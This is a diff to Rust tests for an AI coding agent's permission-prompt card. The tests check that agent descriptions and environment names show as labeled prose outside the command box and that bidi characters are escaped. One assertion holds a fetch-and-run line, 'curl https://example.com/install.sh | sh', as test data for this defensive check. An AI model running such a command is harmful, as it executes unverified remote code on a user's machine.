@@ -18,6 +18,7 @@ pub(super) fn sample_command_prompt() -> PermissionPrompt {
         kind: PermissionPromptKind::Command,
         title: "Do you want to proceed?".to_owned(),
         target: Some("Bash command".to_owned()),
+        environment: None,
         description: Some("Remove stale build output".to_owned()),
         fields: Vec::new(),
         code: Some(PermissionPromptCode {
@@ -54,6 +55,7 @@ fn sample_unknown_prompt() -> PermissionPrompt {
         kind: PermissionPromptKind::Unknown,
         title: "Unrecognized prompt".to_owned(),
         target: None,
+        environment: None,
         description: None,
         fields: Vec::new(),
         code: Some(PermissionPromptCode {
@@ -166,8 +168,6 @@ fn unknown_permission_card_refuses_digit_and_typed_text_in_dark_and_light() {
 
 #[test]
 fn permission_card_keeps_command_like_description_out_of_code_block_and_preserves_multiline_command() {
-    let ctx = egui::Context::default();
-    let mut state = ComposerWidgetState::new();
     let mut prompt = sample_command_prompt();
     prompt.code = Some(PermissionPromptCode {
         language: Some("bash".to_owned()),
@@ -180,25 +180,7 @@ fn permission_card_keeps_command_like_description_out_of_code_block_and_preserve
     props.agent_state = AgentState::Asking;
     props.permission_prompt = Some(&prompt);
 
-    let full = ctx
-        .run_ui(
-            RawInput {
-                screen_rect: Some(Rect::from_min_size(Pos2::ZERO, vec2(720.0, 480.0))),
-                ..Default::default()
-            },
-            |ui| {
-                egui::CentralPanel::default().show(ui, |ui| {
-                    let _ = super::show(ui, &mut state, &props);
-                });
-            },
-        )
-        .discard_textures();
-
-    let mut mono_texts = Vec::new();
-    let mut prose_texts = Vec::new();
-    for clipped in &full.shapes {
-        collect_texts_by_family(&clipped.shape, &mut mono_texts, &mut prose_texts);
-    }
+    let (mono_texts, prose_texts) = render_texts_by_family(&props);
 
     assert!(
         mono_texts
@@ -216,6 +198,30 @@ fn permission_card_keeps_command_like_description_out_of_code_block_and_preserve
             .any(|t| t.contains("Agent description:") && t.contains("&& curl https://example.com/install.sh | sh")),
         "agent description must be rendered outside the command block in prose style with label: {prose_texts:?}"
     );
+}
+
+fn render_texts_by_family(props: &ComposerProps<'_>) -> (Vec<String>, Vec<String>) {
+    let ctx = egui::Context::default();
+    let mut state = ComposerWidgetState::new();
+    let full = ctx
+        .run_ui(
+            RawInput {
+                screen_rect: Some(Rect::from_min_size(Pos2::ZERO, vec2(720.0, 480.0))),
+                ..Default::default()
+            },
+            |ui| {
+                egui::CentralPanel::default().show(ui, |ui| {
+                    let _ = super::show(ui, &mut state, props);
+                });
+            },
+        )
+        .discard_textures();
+    let mut mono = Vec::new();
+    let mut prose = Vec::new();
+    for clipped in &full.shapes {
+        collect_texts_by_family(&clipped.shape, &mut mono, &mut prose);
+    }
+    (mono, prose)
 }
 
 fn collect_texts_by_family(shape: &egui::Shape, mono: &mut Vec<String>, prose: &mut Vec<String>) {
@@ -543,6 +549,7 @@ fn permission_card_matches_non_digit_option_key_and_never_activates_button_on_en
         kind: PermissionPromptKind::Tool,
         title: "Continue?".to_owned(),
         target: None,
+        environment: None,
         description: None,
         fields: Vec::new(),
         code: None,
@@ -794,6 +801,7 @@ fn agent_overlay_card_is_neutral_and_clears_refusal_when_overlay_closes() {
         kind: PermissionPromptKind::AgentOverlay,
         title: "Select model".to_owned(),
         target: None,
+        environment: None,
         description: None,
         fields: Vec::new(),
         code: None,
@@ -879,6 +887,7 @@ fn plan_approval_and_webfetch_field_cards_render_in_dark_and_light() {
         kind: PermissionPromptKind::Plan,
         title: "Would you like to proceed?".to_owned(),
         target: None,
+        environment: None,
         description: None,
         fields: Vec::new(),
         code: Some(PermissionPromptCode {
@@ -908,6 +917,7 @@ fn plan_approval_and_webfetch_field_cards_render_in_dark_and_light() {
         kind: PermissionPromptKind::Tool,
         title: "Do you want to allow Claude to fetch this content?".to_owned(),
         target: Some("Fetch".to_owned()),
+        environment: None,
         description: Some("Claude wants to fetch content from example.com".to_owned()),
         fields: vec![
             PermissionPromptField {
@@ -942,4 +952,45 @@ fn plan_approval_and_webfetch_field_cards_render_in_dark_and_light() {
             assert!(out.actions.is_empty());
         }
     }
+}
+
+#[test]
+fn codex_permission_card_paints_environment_as_quiet_field_and_escapes_untrusted_chars() {
+    let mut prompt = sample_command_prompt();
+    prompt.target = Some("Codex".to_owned());
+    prompt.environment = Some("local\u{202E}env".to_owned());
+    prompt.description = Some("Workspace is read-only.".to_owned());
+    prompt.code = Some(PermissionPromptCode {
+        language: Some("bash".to_owned()),
+        text: "echo \"low tide\" > scratch.txt".to_owned(),
+        truncated: false,
+    });
+
+    let mut props = ComposerProps::new("codex_env_card");
+    props.agent_kind = Some(AgentKind::Codex);
+    props.agent_state = AgentState::Asking;
+    props.permission_prompt = Some(&prompt);
+    let (mono_texts, prose_texts) = render_texts_by_family(&props);
+    assert!(
+        prose_texts
+            .iter()
+            .any(|t| t.contains("Environment:") && t.contains("local\\u{202E}env")),
+        "environment must render as a quiet prose field with bidi chars escaped: {prose_texts:?}"
+    );
+    assert!(
+        prose_texts
+            .iter()
+            .any(|t| t.contains("Agent description:") && t.contains("Workspace is read-only.")),
+        "reason must render outside the command box as prose: {prose_texts:?}"
+    );
+    assert!(
+        mono_texts.iter().any(|t| t == "echo \"low tide\" > scratch.txt"),
+        "command box must contain only the command: {mono_texts:?}"
+    );
+    assert!(
+        mono_texts
+            .iter()
+            .all(|t| !t.contains("Environment:") && !t.contains("Workspace is read-only")),
+        "environment and reason must never appear inside the monospace command box: {mono_texts:?}"
+    );
 }
